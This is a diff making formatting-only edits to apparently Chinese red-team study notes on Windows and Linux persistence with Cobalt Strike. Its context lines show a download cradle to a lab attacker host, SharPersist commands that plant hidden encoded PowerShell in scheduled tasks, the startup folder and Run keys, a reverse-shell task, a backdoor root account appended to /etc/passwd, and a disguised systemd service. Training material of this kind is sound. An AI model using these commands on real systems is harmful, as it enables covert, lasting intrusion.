@@ -51,7 +51,9 @@ echo -n 'IEX (New-Object Net.WebClient).DownloadString("http://nickelviper.com/a
 
 **Cobalt Strike Beacon执行**:
 ```
+
 beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t schtask -c "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden -enc <base64>" -n "Updater" -m add -o hourly
+
 ```
 
 **参数说明**:
@@ -69,6 +71,7 @@ schtasks /create /tn "rev_shell" /tr "C:\programdata\rev.exe" /sc minute /mo 1 /
 ```
 
 **查看和触发**:
+
 ```cmd
 schtasks /query /fo LIST /v
 schtasks /run /tn "任务名"
@@ -83,6 +86,7 @@ schtasks /run /tn "任务名"
 位置: `C:\Users\<用户名>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup`
 
 **使用 SharPersist**:
+
 ```
 beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t startupfolder -c "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden -enc <base64>" -f "UserEnvSetup" -m add
 ```
@@ -101,6 +105,7 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 注册表位置: `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`
 
 **使用 SharPersist**:
+
 ```
 beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t reg -c "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden -enc <base64>" -k "hkcurun" -v "Updater" -m add
 ```
@@ -113,7 +118,7 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 ### 4.2 HKCU vs HKLM 自启动
 
 | 类型 | 触发条件 | 执行上下文 |
-| ------|----------|-----------|
+| ------ | ---------- | ----------- |
 | HKCU Autorun | 配置单元所有者登录 | 该用户上下文 |
 | HKLM Autorun | **任何用户**登录 | 登录用户上下文 (非SYSTEM) |
 
@@ -141,6 +146,7 @@ HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell
 **注意**: SYSTEM进程无法向Web代理认证，必须使用P2P (SMB/TCP) 或 DNS Beacon。
 
 **使用 SharPersist**:
+
 ```
 beacon> upload C:\Payloads\tcp-local_x64.svc.exe
 beacon> mv tcp-local_x64.svc.exe legit-svc.exe
@@ -158,7 +164,7 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 ### 5.2 服务属性速查
 
 | 属性 | 说明 |
-| ------|------|
+| ------ | ------ |
 | **Binary Path** | 服务可执行文件路径 |
 | **Startup Type** | Automatic / Auto(Delayed) / Manual / Disabled |
 | **Service Status** | Running / Stopped / StartPending / StopPending |
@@ -182,7 +188,7 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 ### 6.1 WMI 持久化三要素
 
 | 类 | 用途 |
-| ----|------|
+| ---- | ------ |
 | `__EventConsumer` | 执行的操作 (payload执行) |
 | `__EventFilter` | 触发器条件 (WMI查询) |
 | `__FilterToConsumerBinding` | 将Consumer和Filter绑定 |
@@ -269,7 +275,7 @@ Cobalt Strike 本身不包含专门的持久化命令。所有持久化通过以
 ### 8.2 载荷格式选择
 
 | 场景 | 推荐载荷格式 |
-| ------|-------------|
+| ------ | ------------- |
 | 用户态持久化 | PowerShell cradle / HTA |
 | SYSTEM态持久化 | SVC EXE / TCP Beacon |
 | 有Web代理环境 | DNS Beacon / P2P Beacon |
@@ -304,6 +310,7 @@ crontab -e
 ```
 
 **检查现有Cron**:
+
 ```bash
 grep "CRON" /var/log/syslog
 cat /etc/crontab
@@ -320,6 +327,7 @@ echo "root2:Fdzt.eqJQ4s0g:0:0:root:/root:/bin/bash" >> /etc/passwd
 ### 9.4 Systemd 服务
 
 类似Windows服务，创建systemd unit文件实现开机自启:
+
 ```
 [Unit]
 Description=System Update Service
@@ -349,7 +357,7 @@ WantedBy=multi-user.target
 ### 10.2 持久化选择决策矩阵
 
 | 方法 | 权限需求 | 持久性 | 隐蔽性 | 复杂度 |
-| ------|---------|--------|--------|--------|
+| ------ | --------- | -------- | -------- | -------- |
 | 计划任务 (用户态) | 用户 | 中 | 中 | 低 |
 | 启动文件夹 | 用户 | 低 | 低 | 低 |
 | 注册表 HKCU Run | 用户 | 高 | 中 | 低 |
